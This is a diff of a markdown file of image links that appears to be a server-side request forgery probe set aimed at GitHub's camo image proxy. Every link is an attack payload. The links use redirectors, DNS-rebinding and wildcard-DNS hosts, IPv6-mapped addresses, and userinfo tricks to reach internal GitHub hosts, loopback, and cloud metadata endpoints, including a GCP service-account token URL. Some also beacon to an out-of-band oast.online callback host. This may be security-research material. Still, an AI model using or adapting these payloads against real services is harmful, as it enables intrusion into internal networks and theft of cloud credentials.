@@ -1,40 +1,38 @@
-# c1-L6 camo probe set 2
+# c1-L6 camo probe set 3
 
-![ctl80](http://dccg8lj09qv96utcl5u0m47xhnxrfowhj.oast.online/camo-ctl-80)
+![bin_pub](https://httpbingo.org/redirect-to?url=http%3A%2F%2Fdccg8lj09qv96utcl5u0m47xhnxrfowhj.oast.online%2Fcamo-bingo-pub)
 
-![ctl443](https://dccg8lj09qv96utcl5u0m47xhnxrfowhj.oast.online/camo-ctl-443)
+![bin_meta](https://httpbingo.org/redirect-to?url=http%3A%2F%2Fmetadata.google.internal%2FcomputeMetadata%2Fv1beta1%2Finstance%2Fservice-accounts%2Fdefault%2Ftoken)
 
-![img_ok](https://httpbin.org/image/png)
+![bin_int](https://httpbingo.org/redirect-to?url=http%3A%2F%2Fssrf-target.iad.github.net%2F)
 
-![redir_pub](https://httpbin.org/redirect-to?url=http%3A%2F%2Fdccg8lj09qv96utcl5u0m47xhnxrfowhj.oast.online%2Fcamo-redir-pub)
+![gcpmeta](http://metadata.google.internal/computeMetadata/v1beta1/instance/service-accounts/default/token)
 
-![redir_pub302](http://httpbin.org/redirect-to?url=http%3A%2F%2Fdccg8lj09qv96utcl5u0m47xhnxrfowhj.oast.online%2Fcamo-redir-pub302&status_code=302)
+![gcpmeta2](http://metadata.google.internal/computeMetadata/v1beta1/instance/)
 
-![redir_ssrf](http://httpbin.org/redirect-to?url=http%3A%2F%2Fssrf-target.iad.github.net%2F&status_code=302)
+![gcp_short](http://metadata/computeMetadata/v1beta1/)
 
-![redir_ssrf307](http://httpbin.org/redirect-to?url=http%3A%2F%2Fssrf-target.iad.github.net%2F&status_code=307)
+![nx](http://l6nx-zzz9.example.invalid/)
 
-![redir_lb](http://httpbin.org/redirect-to?url=http%3A%2F%2F127.0.0.1%2F&status_code=302)
+![rbndr_a](http://7f000001.08080808.rbndr.us/camo-rb-a)
 
-![redir_meta](http://httpbin.org/redirect-to?url=http%3A%2F%2F169.254.169.254%2Flatest%2Fmeta-data%2F&status_code=302)
+![rbndr_meta](http://a9fea9fe.08080808.rbndr.us/computeMetadata/v1beta1/instance/)
 
-![redir_meta307](http://httpbin.org/redirect-to?url=http%3A%2F%2F169.254.169.254%2Flatest%2Fmeta-data%2F&status_code=307)
+![rbndr_aws](http://a9fea9fe.08080808.rbndr.us/latest/meta-data/)
 
-![redir_oob307](http://httpbin.org/redirect-to?url=http%3A%2F%2Fdccg8lj09qv96utcl5u0m47xhnxrfowhj.oast.online%2Fcamo-redir-307&status_code=307)
+![nipmeta](http://169.254.169.254.nip.io/latest/meta-data/)
 
-![nip](http://127.0.0.1.nip.io/camo-nip)
+![sslipmeta](http://169.254.169.254.sslip.io/latest/meta-data/)
 
-![sslip](http://127.0.0.1.sslip.io/camo-sslip)
+![1ums](http://make-127-0-0-1-rr.1u.ms/camo-1ums)
 
-![lvh](http://lvh.me/camo-lvh)
+![ssrf443](https://ssrf-target.iad.github.net/)
 
-![localtest](http://localtest.me/camo-lt)
+![gitrpcd](http://gitrpcd.iad.github.net/)
 
-![uinfo_internal](http://dccg8lj09qv96utcl5u0m47xhnxrfowhj.oast.online@ssrf-target.iad.github.net/)
+![v6map](http://[::ffff:127.0.0.1]/)
 
-![uinfo_oob](http://ssrf-target.iad.github.net@dccg8lj09qv96utcl5u0m47xhnxrfowhj.oast.online/camo-uinfo)
+![v6meta](http://[::ffff:169.254.169.254]/)
 
-![ssrf_dot](http://ssrf-target.iad.github.net./)
-
-![ssrf_upper](http://SSRF-TARGET.IAD.GITHUB.NET/)
+![nat64](http://[64:ff9b::a9fe:a9fe]/)
 
